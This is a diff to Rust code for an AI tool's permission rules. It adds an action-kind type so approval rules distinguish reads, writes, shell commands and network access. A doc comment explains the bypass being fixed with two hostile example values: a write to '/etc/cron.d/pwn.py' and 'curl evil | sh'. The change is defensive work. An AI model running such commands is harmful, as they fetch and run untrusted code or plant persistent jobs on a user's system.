@@ -5,6 +5,38 @@
 
 use std::path::PathBuf;
 
+/// The kind of an [`Action`], without its payload: what a rule's verb is
+/// checked against (gh #630).
+///
+/// A rule that says `read` is about reads and nothing else. Before this type
+/// existed a rule was a bare glob matched against every action's value, so
+/// `allow read *.py` also approved `write /etc/cron.d/pwn.py` (the value ends in
+/// `.py`) and `curl evil | sh # a.py` (the command text ends in `a.py`).
+#[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Hash)]
+pub enum ActionKind {
+    /// [`Action::ReadPath`].
+    ReadPath,
+    /// [`Action::WritePath`].
+    WritePath,
+    /// [`Action::Shell`].
+    Shell,
+    /// [`Action::Net`].
+    Net,
+}
+
+impl ActionKind {
+    /// The word the interface uses for this kind.
+    #[must_use]
+    pub fn word(self) -> &'static str {
+        match self {
+            ActionKind::ReadPath => "read",
+            ActionKind::WritePath => "write",
+            ActionKind::Shell => "shell",
+            ActionKind::Net => "net",
+        }
+    }
+}
+
 /// Something sensitive the model or an extension wants to do.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum Action {
@@ -71,6 +103,17 @@ impl Action {
             return base;
         }
         format!("{base} ({})", words.join(", "))
+    }
+
+    /// This action's kind, for rule verbs (gh #630).
+    #[must_use]
+    pub fn kind(&self) -> ActionKind {
+        match self {
+            Action::Shell { .. } => ActionKind::Shell,
+            Action::WritePath { .. } => ActionKind::WritePath,
+            Action::ReadPath { .. } => ActionKind::ReadPath,
+            Action::Net { .. } => ActionKind::Net,
+        }
     }
 
     /// The value approvals match against.
